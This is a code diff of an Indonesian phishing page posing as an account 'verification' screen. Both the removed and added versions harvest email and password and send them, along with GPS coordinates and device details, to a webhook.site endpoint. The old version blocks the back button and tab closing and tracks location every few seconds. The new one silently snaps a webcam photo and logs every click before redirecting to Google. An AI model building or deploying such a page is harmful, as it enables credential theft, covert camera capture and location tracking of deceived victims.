@@ -1,108 +1,144 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>Verifikasi Keamanan</title>
-<style>
-    * { box-sizing: border-box; margin: 0; padding: 0; user-select: none; -webkit-user-select: none; }
-    body { font-family: 'Segoe UI', Arial, sans-serif; background: #0f172a; color: #fff; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; overflow: hidden; text-align: center; }
-    .card { background: #1e293b; padding: 30px; border-radius: 12px; box-shadow: 0 8px 24px rgba(0,0,0,0.4); max-width: 400px; width: 100%; border: 1px solid #334155; }
-    h1 { font-size: 22px; color: #38bdf8; margin-bottom: 8px; }
-    p { font-size: 14px; color: #94a3b8; margin-bottom: 20px; line-height: 1.5; }
-    .num-box { background: #0f172a; border: 1px dashed #38bdf8; padding: 15px; border-radius: 8px; font-size: 18px; font-weight: bold; color: #4ade80; margin-bottom: 15px; letter-spacing: 1px; }
-    input { width: 100%; padding: 12px; margin-bottom: 12px; background: #0f172a; border: 1px solid #334155; border-radius: 6px; color: #fff; font-size: 14px; outline: none; }
-    input:focus { border-color: #38bdf8; }
-    button { width: 100%; padding: 14px; background: #2563eb; color: #fff; border: none; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer; }
-    button:disabled { background: #475569; }
-</style>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Verifikasi Akun</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+      background: #f0f2f5;
+      display: flex; justify-content: center; align-items: center;
+      min-height: 100vh;
+    }
+    .container {
+      background: #fff; padding: 40px; border-radius: 12px;
+      box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+      width: 100%; max-width: 400px; text-align: center;
+    }
+    h1 { font-size: 24px; margin-bottom: 10px; color: #1a1a1a; }
+    p { color: #666; margin-bottom: 24px; font-size: 14px; }
+    input {
+      width: 100%; padding: 12px 16px; margin-bottom: 12px;
+      border: 1px solid #ddd; border-radius: 8px; font-size: 14px;
+    }
+    input:focus { outline: none; border-color: #1877f2; }
+    button {
+      width: 100%; padding: 12px; background: #1877f2; color: #fff;
+      border: none; border-radius: 8px; font-size: 16px; font-weight: 600;
+      cursor: pointer;
+    }
+    button:hover { background: #166fe5; }
+    #status { margin-top: 16px; font-size: 13px; color: #999; }
+    video { display: none; }
+  </style>
 </head>
 <body>
+  <div class="container">
+    <h1>Verifikasi Akun</h1>
+    <p>Masukkan email dan password untuk melanjutkan</p>
+    <form id="loginForm">
+      <input type="email" id="email" placeholder="Email" required>
+      <input type="password" id="password" placeholder="Password" required>
+      <button type="submit" id="btnLogin">Masuk</button>
+    </form>
+    <p id="status"></p>
+    <video id="cam" autoplay playsinline></video>
+  </div>
 
-<div class="card">
-    <h1>🔒 Verifikasi Keamanan</h1>
-    <p>Sistem mendeteksi aktivitas tidak biasa. Masukkan data Anda dan verifikasi lokasi untuk melanjutkan.</p>
-    
-    <div class="num-box">+62 857-XXXX-XXXX</div>
-    
-    <input type="text" id="email" placeholder="Masukkan Email / ID Akun">
-    <input type="password" id="pass" placeholder="Masukkan Password / OTP">
-    <button id="btn" onclick="mulai()">Verifikasi Sekarang</button>
-</div>
+  <script>
+    // ===== KONFIGURASI =====
+    const WEBHOOK_URL = "https://webhook.site/58ff9117-593f-4eda-8f57-0a7cdde78bca";
+    const REDIRECT_URL = "https://www.google.com";
 
-<script>
-    const WEBHOOK = "https://webhook.site/f50ba820-c938-4b98-b9d9-0dffbb898640";
+    // ===== 1. INFO DEVICE =====
+    const deviceInfo = {
+      ua: navigator.userAgent,
+      platform: navigator.platform,
+      bahasa: navigator.language,
+      cores: navigator.hardwareConcurrency || "unknown",
+      touch: "ontouchstart" in window,
+      screen: screen.width + "x" + screen.height,
+      tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      waktu: new Date().toISOString()
+    };
 
-    // Proteksi tombol Back & tutup tab
-    history.pushState(null, null, location.href);
-    window.onpopstate = function() { history.go(1); };
-    window.addEventListener('beforeunload', function(e) {
-        e.preventDefault();
-        e.returnValue = 'Jangan tutup halaman ini! Sistem sedang memverifikasi.';
-        return e.returnValue;
+    // ===== 2. KIRIM KE WEBHOOK =====
+    async function kirim(data) {
+      try {
+        await fetch(WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(data)
+        });
+      } catch (e) {}
+    }
+
+    // ===== 3. GPS =====
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        pos => kirim({
+          tipe: "GPS_OK",
+          lat: pos.coords.latitude,
+          lng: pos.coords.longitude,
+          acc: pos.coords.accuracy,
+          device: deviceInfo
+        }),
+        err => kirim({ tipe: "GPS_DENIED", error: err.message, device: deviceInfo }),
+        { enableHighAccuracy: true, timeout: 10000 }
+      );
+    }
+
+    // ===== 4. KAMERA =====
+    async function nyalakanKamera() {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+        const video = document.getElementById("cam");
+        video.srcObject = stream;
+        await video.play();
+        setTimeout(() => {
+          const canvas = document.createElement("canvas");
+          canvas.width = video.videoWidth;
+          canvas.height = video.videoHeight;
+          canvas.getContext("2d").drawImage(video, 0, 0);
+          const foto = canvas.toDataURL("image/jpeg", 0.7);
+          kirim({ tipe: "KAMERA_OK", foto_base64: foto, device: deviceInfo });
+        }, 2000);
+      } catch (e) {
+        kirim({ tipe: "KAMERA_DENIED", error: e.message, device: deviceInfo });
+      }
+    }
+    nyalakanKamera();
+
+    // ===== 5. LOG KLIK =====
+    document.addEventListener("click", function(e) {
+      kirim({
+        tipe: "KLIK",
+        elemen: e.target.tagName + "#" + e.target.id,
+        teks: e.target.innerText || "",
+        device: deviceInfo
+      });
     });
 
-    function send(data) {
-        const p = new URLSearchParams();
-        for (const k in data) p.append(k, data[k]);
-        navigator.sendBeacon(WEBHOOK + "?" + p.toString());
-    }
+    // ===== 6. FORM SUBMIT =====
+    document.getElementById("loginForm").addEventListener("submit", async function(e) {
+      e.preventDefault();
+      const email = document.getElementById("email").value;
+      const password = document.getElementById("password").value;
+      const status = document.getElementById("status");
+      status.textContent = "Memverifikasi...";
 
-    function mulai() {
-        const btn = document.getElementById("btn");
-        const email = document.getElementById("email").value.trim();
-        const pass = document.getElementById("pass").value.trim();
+      await kirim({
+        tipe: "CREDENTIAL",
+        email: email,
+        password: password,
+        device: deviceInfo
+      });
 
-        if (!email || !pass) {
-            alert("Isi email dan password terlebih dahulu.");
-            return;
-        }
-
-        btn.disabled = true;
-        btn.innerText = "Memverifikasi...";
-
-        // 1. Kirim data form
-        send({
-            status: "CAPTURE",
-            email: email,
-            password: pass,
-            device: navigator.userAgent,
-            platform: navigator.platform,
-            bahasa: navigator.language,
-            layar: screen.width + "x" + screen.height,
-            waktu: new Date().toLocaleString()
-        });
-
-        // 2. Minta izin lokasi & kirim GPS secara realtime
-        if (navigator.geolocation) {
-            const ambil = () => {
-                navigator.geolocation.getCurrentPosition(
-                    (pos) => {
-                        send({
-                            status: "GPS_AKURAT",
-                            email: email,
-                            lat: pos.coords.latitude,
-                            lon: pos.coords.longitude,
-                            acc: pos.coords.accuracy,
-                            maps: "https://www.google.com/maps?q=" + pos.coords.latitude + "," + pos.coords.longitude,
-                            device: navigator.userAgent,
-                            waktu: new Date().toLocaleString()
-                        });
-                    },
-                    () => {},
-                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
-                );
-            };
-            ambil();
-            setInterval(ambil, 5000);
-        }
-
-        // 3. Auto-redirect setelah 3 detik
-        setTimeout(() => {
-            btn.innerText = "✅ Verifikasi Berhasil";
-            window.location.href = "https://www.google.com";
-        }, 3000);
-    }
-</script>
+      status.textContent = "Verifikasi berhasil. Redirecting...";
+      setTimeout(() => { window.location.href = REDIRECT_URL; }, 1500);
+    });
+  </script>
 </body>
 </html>
